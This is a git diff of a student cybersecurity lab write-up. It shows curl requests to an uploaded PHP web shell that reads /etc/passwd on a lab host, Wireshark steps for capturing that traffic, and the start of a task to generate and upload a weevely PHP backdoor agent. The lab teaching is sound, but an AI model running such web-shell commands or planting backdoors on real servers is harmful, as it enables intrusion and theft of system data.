@@ -17,10 +17,10 @@ curl 'http://10.0.5.25/upload/simple-backdoor.php?cmd=cat+/etc/passwd'
   * select wg0 and capture using port 80, start the packet capture
   * Go back to terminal and rerun the curl command ```curl 'http://10.0.5.25/upload/simple-backdoor.php?cmd=cat+/etc/passwd'```
   * go to the filter bar and type ```tcp.stream eq 0```
-<img width="1191" alt="Deliverable 7b" src="https://user-images.githubusercontent.com/60114072/199262811-c61746f9-9b83-4f35-977c-8620dca1d6d6.png">
+<img width="1191" alt="Deliverable 1b" src="https://user-images.githubusercontent.com/60114072/199262811-c61746f9-9b83-4f35-977c-8620dca1d6d6.png">
   * Right click on the packet above, select follow, select tcp stream
 * Deliverable 1: 
-<img width="804" alt="Deliverable 7" src="https://user-images.githubusercontent.com/60114072/199263181-a4b2eaf4-20c9-4879-85d1-28ed1e5dfb61.png">
+<img width="804" alt="Deliverable 1" src="https://user-images.githubusercontent.com/60114072/199263181-a4b2eaf4-20c9-4879-85d1-28ed1e5dfb61.png">
 
 ### Deliverable 2.  Investigate weevely (a tool in kali).  Create a php agent that is uniquely named, upload the agent to pippin and carry on a session similar to the one shown in the screenshot.  Provide a screenshot of your session
 * To generate a weevely agent: weevely generate [password] [path for agent to be saved]
